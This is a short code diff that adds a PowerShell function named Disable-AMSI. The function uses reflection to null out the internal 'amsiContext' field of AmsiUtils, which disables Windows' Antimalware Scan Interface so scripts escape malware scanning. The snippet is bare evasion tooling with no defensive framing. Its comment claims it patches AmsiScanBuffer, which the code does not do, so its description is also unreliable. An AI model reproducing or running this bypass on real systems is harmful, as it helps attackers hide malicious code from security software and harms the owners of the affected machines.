@@ -1,0 +1,7 @@
+# Disable AMSI by patching AmsiScanBuffer
+function Disable-AMSI {
+    $amsiDll = [System.Reflection.Assembly]::LoadWithPartialName("System.Security")
+    $amsiType = [Type]::GetType("System.Management.Automation.AmsiUtils", $true)
+    $amsiField = $amsiType.GetField("amsiContext", [System.Reflection.BindingFlags]'NonPublic,Static')
+    $amsiField.SetValue($null, [IntPtr]::Zero)
+}
